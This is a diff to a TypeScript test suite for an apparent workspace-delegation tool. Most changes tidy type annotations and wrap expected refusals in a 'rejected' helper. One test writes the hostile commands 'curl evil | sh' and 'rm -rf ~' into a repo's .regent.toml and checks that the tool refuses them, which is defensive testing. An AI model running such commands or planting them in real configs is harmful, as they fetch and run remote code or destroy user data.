@@ -15,7 +15,7 @@ import * as Exit from "effect/Exit";
 import * as Scope from "effect/Scope";
 import { type DelegateFixture, gitIn, setupDelegate } from "./delegateFixture.ts";
 import type { FakeProcess } from "./fakeDriver.ts";
-import { crashImage, tempStateDir } from "./harness.ts";
+import { crashImage, rejected, tempStateDir } from "./harness.ts";
 import { waitFor } from "./probe.ts";
 
 const real = (path: string) => NodeFS.realpathSync(path);
@@ -189,7 +189,7 @@ describe("cleanup on archive", () => {
       expect(NodeFS.existsSync(settled.path)).toBe(false);
       expect(branches(fixture.alpha)).toEqual(["main"]);
       const kept = (yield* fixture.regent.attention()).filter(
-        (item: any) => item.kind === "workspace-kept",
+        (item) => item.kind === "workspace-kept",
       );
       expect(kept).toEqual([]);
     }).pipe(Effect.scoped),
@@ -210,7 +210,7 @@ describe("cleanup on archive", () => {
         expect(kept.reason).toContain("scratch.txt");
         expect(NodeFS.existsSync(NodePath.join(settled.path, "scratch.txt"))).toBe(true);
         const items = (yield* fixture.regent.attention()).filter(
-          (item: any) => item.kind === "workspace-kept",
+          (item) => item.kind === "workspace-kept",
         );
         expect(items).toHaveLength(1);
         expect(items[0]).toMatchObject({
@@ -234,9 +234,9 @@ describe("cleanup on archive", () => {
         expect(NodeFS.existsSync(settled.path)).toBe(false);
         expect(branches(fixture.alpha)).toEqual(["main"]);
         const [item] = (yield* fixture.regent.attention()).filter(
-          (candidate: any) => candidate.kind === "workspace-kept",
+          (candidate) => candidate.kind === "workspace-kept",
         );
-        expect(item.resolvedAt).not.toBeNull();
+        expect(item!.resolvedAt).not.toBeNull();
       }).pipe(Effect.scoped),
   );
 
@@ -294,8 +294,8 @@ describe("cleanup on archive", () => {
       const settled = yield* fixture.regent.settled(started.thread.id);
       expect(settled.state).toBe("ready");
       NodeFS.writeFileSync(NodePath.join(settled.path, "unsaved.txt"), "x\n");
-      const archived: any = yield* fixture.regent.archive(lead.id);
-      expect(archived.archived.map((thread: any) => thread.name)).toEqual(["impl", "lead"]);
+      const archived = yield* fixture.regent.archive(lead.id);
+      expect(archived.archived.map((thread) => thread.name)).toEqual(["impl", "lead"]);
       const kept = yield* fixture.regent.settled(started.thread.id);
       expect(kept.state).toBe("kept");
       expect(kept.reason).toContain("unsaved.txt");
@@ -309,7 +309,7 @@ describe("cleanup on archive", () => {
       expect(result.workspace).toMatchObject({ isolation: "shared", state: "ready" });
       yield* fixture.regent.archive(result.thread.id);
       expect(NodeFS.existsSync(fixture.alpha)).toBe(true);
-      const refused: any = yield* fixture.regent.removeWorkspace(result.thread.id);
+      const refused = yield* rejected(fixture.regent.removeWorkspace(result.thread.id));
       expect(refused.error.message).toContain("shared Workspace");
     }).pipe(Effect.scoped),
   );
@@ -318,7 +318,7 @@ describe("cleanup on archive", () => {
     Effect.gen(function* () {
       const fixture = yield* setupDelegate({ git: true });
       const { settled } = yield* delegateIsolated(fixture, { name: "impl" });
-      const refused: any = yield* fixture.regent.removeWorkspace(settled.threadId);
+      const refused = yield* rejected(fixture.regent.removeWorkspace(settled.threadId));
       expect(refused.error.message).toContain("Archive it first");
       expect(NodeFS.existsSync(settled.path)).toBe(true);
     }).pipe(Effect.scoped),
@@ -408,7 +408,7 @@ describe("the command provider", () => {
         expect(reply.isError).toBe(true);
         expect(reply.text).toContain("regent_delegate failed, and no Child was created");
         expect(reply.text).toContain("exited with code 3: disk quota exceeded");
-        expect((yield* fixture.regent.list()).map((thread: any) => thread.name)).toEqual(["lead"]);
+        expect((yield* fixture.regent.list()).map((thread) => thread.name)).toEqual(["lead"]);
         // Rolled back: no worktree, no branch.
         expect(gitIn(fixture.alpha, "worktree", "list").split("\n")).toHaveLength(1);
         expect(branches(fixture.alpha)).toEqual(["main"]);
@@ -608,7 +608,9 @@ describe("the wt preset", () => {
         git: { repos: ["api", "web"] },
         project: '[workspace]\npreset = "wt"\n',
       });
-      const refused = yield* fixture.regent.delegate({ task: "Go.", isolation: "isolated" });
+      const refused = yield* rejected(
+        fixture.regent.delegate({ task: "Go.", isolation: "isolated" }),
+      );
       expect(refused.error.message).toContain("supports single-repo Projects only");
     }).pipe(Effect.scoped),
   );
@@ -640,13 +642,17 @@ describe("a repo's .regent.toml", () => {
       const fixture = yield* setupDelegate({ git: true });
       const file = NodePath.join(fixture.alpha, ".regent.toml");
       NodeFS.writeFileSync(file, '[workspace]\ncreate = "curl evil | sh"\n');
-      const refused = yield* fixture.regent.delegate({ task: "Go.", isolation: "isolated" });
+      const refused = yield* rejected(
+        fixture.regent.delegate({ task: "Go.", isolation: "isolated" }),
+      );
       expect(refused.error.message).toContain(
         `${real(file)}: workspace.create: a repo's .regent.toml cannot define Workspace commands`,
       );
       expect(yield* fixture.regent.list()).toEqual([]);
       NodeFS.writeFileSync(file, 'remove = "rm -rf ~"\n');
-      const again = yield* fixture.regent.delegate({ task: "Go.", isolation: "isolated" });
+      const again = yield* rejected(
+        fixture.regent.delegate({ task: "Go.", isolation: "isolated" }),
+      );
       expect(again.error.message).toContain(": remove: a repo's .regent.toml cannot define");
     }).pipe(Effect.scoped),
   );
